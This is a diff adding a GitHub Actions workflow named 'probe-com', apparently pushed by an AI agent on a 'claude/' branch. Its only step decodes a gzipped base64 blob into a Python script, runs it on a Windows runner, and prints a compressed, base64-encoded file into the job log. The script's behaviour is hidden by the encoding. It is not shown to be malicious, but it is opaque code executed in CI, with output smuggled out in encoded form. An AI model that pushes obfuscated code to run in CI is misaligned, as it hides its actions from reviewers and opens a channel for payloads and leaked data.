@@ -1,0 +1,30 @@
+name: probe-com
+on:
+  push:
+    branches: [claude/project-thread-7t22ef]
+    paths: ['.github/workflows/probe-com.yml']
+permissions:
+  contents: read
+jobs:
+  probe:
+    runs-on: windows-2025
+    timeout-minutes: 10
+    steps:
+      - name: lzx
+        shell: bash
+        run: |
+          base64 -d <<'B64' | gunzip > gen.py
+          H4sICG8nL2sCA2dlbjIucHkAbVRNb9swDL3nVwgCAlirp6Wr0W7ZfFpXoEBbDG23wzIfZEtutNqSJ8lIP9D/PlJOnaSIDjIt0Y+P
+          fKR121kXiBNG2jYlvi87ZyvlfUrunnSXklJ4dZzBW2PLiSP52pVfx0dyxCYr66SHiwUVTbcUNCW0VCE+70TbRkOqZjipRKmNCmiu
+          NCCs0KqdaBUarQjVEg2C2x9Di4lUNQnqISSGzScEFoaiNJqrpW4UaZRJPCNfiZnD5QEw5NXS6kolkRmLrk6F3hniF3NTcGUqK1XC
+          JrYPgFYCXG0dMcAiJTVgQvZePymiDVkk9B8yX0QSh7MZSwc+HzfmyWy2eTnamBmYRUqOD7OMpZHG/gUhyn0hdnCzt0EA+dPJLGPF
+          UBdkH2Uo4ismpFMiRRCYhjJ9q5wIKon5rWuJy3ZQv5o+4/cvz/olSlNSxldOgzsCsC8DOhcdOMsd76G8EQTPyAGhXMo6oowgKCX/
+          a7VJFpTfqEC+DW1wBV/cqrZrgFg+9e84tAcl07USg+up9ven2qkqWPc4OnP6er+Gyq0Zj667cAZZInpu+mY8Pzf13vNL8YBRbkDy
+          fCqRAKo/BrBt52AitiO8nmlrbh87lV/e/D7/QQvIPhaKYRkg56E4m6HirscStOJeYaaA9uEM9p3CgazVUlX3+a3rgYMPEro038I4
+          /f7r6ufFBRtlrlBgD2OsZIJjynEb1VjM3n8uhsqyLdkltEpUrQIWDvV2SsiEbfoCZuMAh2PqyVSSqYd8oDJJNY5PGkdPstefBC+P
+          s/WdZDBciE59JwwPD+FNWwE6m/wHsGFFXH0EAAA=
+          B64
+          python gen.py
+          echo BEGIN-span
+          gzip -9c span.txt | base64 -w 4000
+          echo END-span
